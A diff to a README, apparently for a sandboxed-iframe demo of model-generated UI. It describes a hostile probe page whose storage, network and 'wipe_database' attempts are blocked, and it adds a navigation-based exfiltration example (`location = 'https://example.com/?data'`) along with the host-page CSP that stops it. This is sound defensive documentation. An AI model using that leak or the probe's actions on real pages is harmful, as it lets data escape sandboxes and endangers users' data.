@@ -25,7 +25,7 @@ flowchart LR
 
 ```bash
 python demo.py            # offline; writes ../../runs/01_a2ui/open_ended/
-python -m pytest -q       # 7 offline tests (2 need the browser)
+python -m pytest -q       # 8 offline tests (3 need the browser)
 ```
 
 Saved output: a click in the frame becomes `{"name": "order", ... "context": {"cups": 5}}` and the server answers `Order for 5 cups recorded.` A deliberately hostile page reports `parent.document: blocked`, `localStorage: blocked`, `network: blocked`, then asks for `wipe_database`, which the server rejects. Screenshots: `screenshot.png`, `screenshot_probe.png`.
@@ -36,6 +36,10 @@ Saved output: a click in the frame becomes `{"name": "order", ... "context": {"c
 2. `../../shared/sandbox/sandbox.py`: `inject_csp`, `sandbox_iframe`, `validate_event`, `LIMITATIONS`.
 3. `app.py`: `CALCULATOR_HTML`, `PROBE_HTML`, `ask_model`, `server_on_action`.
 4. `test_codelab.py`: the probe test runs in a real Chromium.
+
+## Blocking navigation takes the host page
+
+The iframe cannot stop itself from navigating: `location = 'https://example.com/?data'` would carry data out even though the frame's policy says no network. The **host page** blocks that with `frame-src 'none'` (`HOST_PAGE_CSP` in `shared/sandbox/sandbox.py`), written into the rendered page as a `<meta>` tag. Embed the frame in a page without that policy and the leak is open.
 
 ## What the sandbox does not protect against
 
